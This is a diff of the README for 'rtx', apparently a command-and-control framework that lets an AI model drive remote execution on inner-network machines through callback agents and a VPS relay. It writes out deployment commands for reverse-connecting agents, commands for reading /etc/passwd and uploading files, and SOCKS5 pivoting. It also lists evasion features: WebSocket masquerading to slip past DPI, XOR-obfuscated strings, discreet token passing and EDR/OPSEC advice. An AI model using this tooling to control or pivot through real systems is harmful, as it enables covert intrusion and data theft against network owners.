@@ -27,16 +27,16 @@ Local (AI / brain)                VPS (relay server)               Inner-network
 
 **Design highlights**:
 - **Brain outside, executor inside**: API keys / model inference never land on the inner network; agents don't need outbound access to model APIs
-- **Executor is a ~5.8MB static binary**: Go standard library + vendored yamux (MPL-2.0), offline-reproducible build, cross-platform (Linux / Windows / macOS / ARM)
+- **Executor is a static binary (~5.4–6.7 MB depending on platform)**: Go standard library + vendored yamux (MPL-2.0), offline-reproducible build, cross-platform (Linux / Windows / macOS / ARM)
 - **Reverse RPC**: agents dial out, punching through NAT and multi-hop tunnels, with automatic reconnection (random jitter)
-- **Remote execution for AI**: agents act as AI execution endpoints — commands run natively on the target (Linux= bash / Windows= cmd), results return locally
+- **Remote execution for AI**: agents act as AI execution endpoints — commands run on the target (`/bin/sh -c` on Unix; embedded busybox `sh -c` on Windows, falling back to `cmd /c`), results return locally
 - **Built-in pivoting (v1.5, SOCKS5)**: multiplexed over the existing control connection (yamux) with the listener on the **controller** side — the target gains **no new listening port, no extra binary, no extra connection**; `socks5h` (remote DNS) so inner-network names resolve on the agent side; hosts without egress chain in via `rtx socks -expose` on the pivot (v1.6) + `-proxy socks5://<pivot>:1080 -tls -pin`
 
 ## Components
 
 | Component | Description |
 |---|---|
-| `agent` | Executor: dials back to server, handles exec/read/write/list/info/upload/download/kill; callbacks via TCP/TLS/ws/wss; Windows build embeds busybox (Unix-syntax exec) |
+| `agent` | Executor: dials back to server, handles exec/read/write/list/info/upload/download/kill, background tasks (execbg/bgstatus/logtail/bgcancel) and SOCKS5 pivot tasks (socks/socksexpose); callbacks via TCP/TLS/ws/wss; Windows build embeds busybox (Unix-syntax exec) |
 | `server` | Controller: agent registry + control HTTP API + task routing |
 | `rtx` | CLI: dispatch tasks through the control API |
 | `rtxctl` | Convenience wrapper: token management, default agent, enter/exit/connect (TUI node picker) |
@@ -46,33 +46,35 @@ Local (AI / brain)                VPS (relay server)               Inner-network
 ## Quick start
 
 ```bash
-# Build (pure standard library, no third-party deps)
+# Build (standard library + vendored yamux, builds offline)
 go build -ldflags="-s -w" -trimpath -o bin/server ./cmd/server
 go build -ldflags="-s -w" -trimpath -o bin/rtx ./cmd/rtx
 CGO_ENABLED=0 GOOS=linux GOARCH=amd64 go build -ldflags="-s -w" -trimpath -o bin/agent-linux-amd64 ./cmd/agent
 
 # 1. Start server on a public VPS (relay controller)
-#    :9000 accepts agent callbacks (public — open in cloud security group); control API binds 127.0.0.1 only
+#    :9000 accepts agent callbacks (public — open in cloud security group)
+#    --ctrl 127.0.0.1:9001 binds the control API to loopback only
 RTX_TOKEN=<strong-random-token> ./server -l :9000 --ctrl 127.0.0.1:9001   # or -t (visible in ps) / -tf <file>
 
 # 2. Local tunnel to the control API
 ssh -N -f -L 9001:127.0.0.1:9001 root@<vps>
 
-# 3. Deploy agent on the inner-network machine (zero-dependency, upload and run; see bin/ for platforms)
+# 3. Deploy agent on the inner-network machine (single static file; prebuilt archives on GitHub Releases)
 RTX_TOKEN=<token> ./agent-linux-amd64 -c <vps>:9000 -i <unique-host-name> -q
-#   token 三种传法（按隐蔽性排序）：RTX_TOKEN=<t>（推荐） > -tf <文件> > -t <t>（进 ps cmdline）
-#   目标机上任何用户都能读 /proc/<pid>/cmdline ⇒ 部署脚本别写 -t
+#   token delivery (most discreet first): RTX_TOKEN=<t> (recommended) > -tf <file> > -t <t> (shows up in ps cmdline)
+#   any local user can read /proc/<pid>/cmdline ⇒ avoid -t in deployment scripts
 
 # TLS channel (v1.1, recommended when agents dial the public server directly):
 #   add -tls to server (auto-generates cert & prints pin fp); agent dials with -tls -pin <fp>
-./server -l :9000 -t <token> --ctrl 127.0.0.1:9001 -tls
-./agent-linux-amd64 -c <vps>:9000 -t <token> -i <name> -tls -pin <server-fp>
+RTX_TOKEN=<token> ./server -l :9000 --ctrl 127.0.0.1:9001 -tls
+RTX_TOKEN=<token> ./agent-linux-amd64 -c <vps>:9000 -i <name> -tls -pin <server-fp>
 
 # WebSocket callback (v1.2, for HTTP-whitelist/DPI egress):
-#   server: add -wsl :19080 (-tls makes it wss); agent dials with -c ws:// or -c wss://
-./server -l :9000 -t <token> --ctrl 127.0.0.1:9001 -wsl :19080
-./agent -c ws://<vps>:19080 -t <token> -i <name>          # ws (plaintext)
-./agent -c wss://<vps>:19080 -t <token> -tls -pin <fp>    # wss (TLS)
+#   server: -wsl :19080 listens for ws; add -tls to make it wss; agent dials -c ws:// or -c wss://
+RTX_TOKEN=<token> ./server -l :9000 --ctrl 127.0.0.1:9001 -wsl :19080
+RTX_TOKEN=<token> ./agent -c ws://<vps>:19080 -i <name>                         # ws (plaintext)
+RTX_TOKEN=<token> ./server -l :9000 --ctrl 127.0.0.1:9001 -wsl :19080 -tls      # wss
+RTX_TOKEN=<token> ./agent -c wss://<vps>:19080 -i <name> -tls -pin <fp>         # wss (TLS)
 
 # 4. Operate locally (rtxctl wraps token / default agent)
 rtxctl connect          # TUI picker → enter an execution environment
@@ -81,6 +83,25 @@ rtxctl exec -cmd "whoami"
 rtxctl read -path /etc/passwd
 rtxctl upload -path /tmp/x -file ./local
 ```
+
+### Long-running tasks & pivoting
+
+`rtxctl` below assumes a default agent is set (`rtxctl use <agent>` or `rtxctl connect`); `rtx` needs `-ctrl` and `RTX_TOKEN` if called directly.
+
+```bash
+# Background tasks (Phase B) — long commands return a bg id immediately
+rtxctl bgexec -cmd "<long-running-command>"      # prints a bg id
+rtxctl bgstatus -bgid <bg-id> -limit 4096        # state + exit code + stdout/stderr tail
+rtxctl bgcancel -bgid <bg-id>                    # kill the background process
+
+# SOCKS5 pivot through an agent's network (listener on the controller side by default)
+rtxctl socks -agent <id> -listen 127.0.0.1:1080
+rtxctl socks -list
+rtxctl socks -stop <mux>
+# -expose moves the listener to the agent itself (only for reaching a host with no egress)
+```
+
+MCP equivalents: `rtx_bgexec` / `rtx_bgstatus` / `rtx_bgcancel` and `rtx_socks_up` (with `mode=ctrl|expose`) / `rtx_socks_down` / `rtx_socks_list`.
 
 ## Practical chain: local model + inner-network target + VPS relay (most common)
 
@@ -96,7 +117,7 @@ Local AI ─SSH tunnel─▶ VPS server ─▶ inner agent ─▶ target exec (c
 ```bash
 # 1) Run server on VPS (C2 relay) — open port 9000 in the cloud security group
 TOKEN=$(openssl rand -hex 16)
-RTX_TOKEN="$TOKEN" ./server-linux-amd64 -l :9000 --ctrl 127.0.0.1:9001   # add -tls / -wsl; or -t / -tf
+RTX_TOKEN="$TOKEN" ./server-linux-amd64 -l :9000 --ctrl 127.0.0.1:9001 -tls   # or -wsl for ws/wss
 # 2) Reach the control API from local
 ssh -N -f -L 9001:127.0.0.1:9001 root@<vps>
 # 3) Configure locally
@@ -107,7 +128,7 @@ RTX_TOKEN="$TOKEN" ./agent -c <vps>:9000 -i <name> -tls -pin <server-fp> -q   # 
 rtxctl ls && rtxctl exec -cmd "whoami"
 ```
 
-Agent callback mode by egress: **TCP** (default) / **TLS** (`-tls -pin`) / **ws|wss** (HTTP-whitelist/DPI, `-c ws://`); multi-hop inner networks use Stowaway port delivery and the agent dials the nearest hop. Windows agents embed busybox (Unix syntax).
+Agent callback mode by egress: **TCP** (default) / **TLS** (`-tls -pin`) / **ws|wss** (HTTP-whitelist/DPI, `-c ws://`); multi-hop inner networks can use rtx's own SOCKS5 pivot (`rtx socks -expose` on the pivot, then `-proxy socks5://<pivot>:1080 -tls -pin`) — Stowaway port delivery still works if that is already what you use. Windows agents embed busybox (Unix syntax).
 
 ### Troubleshooting
 - `rtxctl ls` empty → check the local tunnel, VPS server, token
@@ -117,21 +138,21 @@ Agent callback mode by egress: **TCP** (default) / **TLS** (`-tls -pin`) / **ws|
 ## Remote reachability scenarios
 
 - Local machine can't reach the target but an online agent can → deploy the agent on the reachable host; all AI operations are tunneled there
-- **Target can reach your local machine directly (same VPN / you have a public IP) → no VPS needed**: run the server locally, agent dials `-c <your-IP>:<port>`; `--ctrl` still binds `127.0.0.1`. Verify reachability from the **target side** (`nc -z`) — testing your own VPN/tun IP from the server host can give a false negative (see Security)
+- **Target can reach your local machine directly (same VPN / you have a public IP) → no VPS needed**: run the server locally with `--ctrl 127.0.0.1:9001`, agent dials `-c <your-IP>:<port>`. Verify reachability from the **target side** (`nc -z`) — testing your own VPN/tun IP from the server host can give a false negative (see Security)
 - Multi-layer inner networks → agents dial back via tunnel port-forwarding / SOCKS5 (`-proxy`)
 - AI integration → Claude Code MCP (`rtx_mcp_server.py`), AI calls rtx_* tools to execute on agents
 
 ## Build artifacts
 
-~5.8MB per platform (stripped): darwin / linux-amd64 / linux-arm64 / windows-amd64 / windows-arm64
-(`-ldflags="-s -w"` + CGO=0 + pure standard library + vendored yamux; the yamux vendor in v1.5 grew it from the early ~3MB, so the legacy "3MB" claim is stale)
+Six platform archives (stripped): darwin-amd64 / darwin-arm64 / linux-amd64 / linux-arm64 / windows-amd64 / windows-arm64. Each archive contains `agent` (~5.4–6.7 MB), `server` (~6.5–7.3 MB), `rtx` (~5.9–6.6 MB) and `PLATFORM.txt`.
+(`-ldflags="-s -w"` + CGO=0 + standard library + vendored yamux; the yamux vendor in v1.5 grew the binaries, so the legacy "3MB" claim is stale)
 
 ## Security
 
-- Control API binds 127.0.0.1 only (accessed locally via SSH tunnel)
+- Control API is **not loopback-only by default**: `--ctrl` defaults to `:9001` (all interfaces) → always pass `--ctrl 127.0.0.1:9001` and access it via an SSH tunnel; never expose the control API
 - Agent registration requires token authentication
 - **TLS channel (v1.1)**: server `-tls` self-signed cert + agent `-tls -pin <fp>` certificate pinning
-- **Static hardening (v1.1)**: neutral module path, XOR-obfuscated key strings, silenced help text
+- **Static hardening (v1.1)**: neutral module path, XOR-obfuscated key strings, silenced flag help text (agent)
 - Operational note: on EDR-monitored hosts, deploy agents through legitimate channels; kill and clean up residuals afterwards
 
 ### Operational OPSEC notes (empirically confirmed 2026-11, HTB Takeoff, local-machine-as-server)
@@ -173,7 +194,7 @@ Agent callback mode by egress: **TCP** (default) / **TLS** (`-tls -pin`) / **ws|
   - `bgstatus` — query state (running/done/failed) + exit code + stdout/stderr tail (default 4KB, `-limit` configurable).
   - `logtail` — tail-only variant for incremental polling.
   - `bgcancel` — kill the bg process; marks finished/exit=-1 immediately (no status-poll race).
-  - MCP tools `rtx_bg_exec` / `rtx_bg_status` / `rtx_bg_cancel`; `bg_exec` returns instantly so the MCP layer stays responsive during long tasks.
+  - MCP tools `rtx_bgexec` / `rtx_bgstatus` / `rtx_bgcancel`; `bgexec` returns instantly so the MCP layer stays responsive during long tasks.
 - **Bug fixes**: `rtx_enter` utf-8 crash — rtxctl `$AG` immediately followed by a full-width paren `（` (U+FF08, 0xef..) glued the 0xef byte to the var name under `set -u`, firing `AG\xef: unbound variable` to stderr and breaking MCP's text-mode decode; brace-isolated as `${AG}`. `rtx_write` content path now base64-encodes before passing to rtxctl (agent `TaskWrite` expects base64, raw content caused "illegal base64 data"). `subprocess.run(encoding="utf-8", errors="replace")` defense-in-depth in the MCP server.
 - **Full platform matrix**: prebuilt release archives for darwin/linux/windows × amd64/arm64, each containing agent + server + rtx.
 
@@ -183,12 +204,12 @@ Agent callback mode by egress: **TCP** (default) / **TLS** (`-tls -pin`) / **ws|
   - `CLAUDE.md` — **Claude Code** project guide
   - `opencode.json` — **OpenCode** config: a `build` agent (auto-allows `go build`/`go vet`/`gofmt`/`git`) plus rtx MCP registration
   - Claude Code MCP is registered **globally** (user scope, `~/.claude.json`), so `rtx_*` tools are available in every project rather than only here
-- **`rtx_mcp_server.py` added to the repo**: the stdio MCP server exposing `rtx_ls` / `rtx_enter` / `rtx_exec` / `rtx_read` / `rtx_write` / `rtx_upload` / `rtx_download` / `rtx_info` / `rtx_exit` was referenced by the docs but missing from the tree; it now ships with the project (stdlib only, no third-party deps).
+- **`rtx_mcp_server.py` added to the repo**: the stdio MCP server exposing `rtx_ls` / `rtx_enter` / `rtx_exec` / `rtx_read` / `rtx_write` / `rtx_list` / `rtx_upload` / `rtx_download` / `rtx_info` / `rtx_exit` (10 tools) was referenced by the docs but missing from the tree; it now ships with the project (stdlib only, no third-party deps).
 
 ### v1.2 (2026-09)
 - **Self-contained WebSocket callback (`ws://` / `wss://`)**: agents masquerade as HTTP/WebSocket traffic without any extra tunnel tool on the target — pierces HTTP-whitelist/DPI egress; wss (WS over TLS, reusing `-tls -pin` cert pinning) provides encryption. Multi-hop inner networks can still layer Stowaway port delivery.
 - **Windows agent embeds busybox**: run commands with **Unix syntax** on Windows targets (`ls`/`cat`/`grep`/`sed`/`wget`/pipes/`for` loops); paths use `C:/forward-slash` (`$TEMP` works) instead of low-level PowerShell/cmd; native Windows exes (`ipconfig`/`netstat`...) transparently run through busybox sh.
-- **Execution semantics fix**: removed the bridge to the local Kali execution backend in `rtxctl` — agent commands always run in the agent's **native OS** (Linux=bash / Windows=busybox sh or cmd), no longer assuming Kali semantics; use the local Kali environment for Kali toolchains.
+- **Execution semantics fix**: removed the bridge to the local Kali execution backend in `rtxctl` — agent commands always run in the agent's **native OS** (Unix=`/bin/sh` / Windows=busybox sh or cmd), no longer assuming Kali semantics; use the local Kali environment for Kali toolchains.
 
 ### v1.1 (2026-09)
 - **TLS channel**: server `-tls` auto-generates a self-signed cert and prints its fingerprint (`pin(fp)`); agent dials with `-tls -pin <fp>` (certificate pinning against MITM/sniffing). Recommended when agents connect to the public server directly.
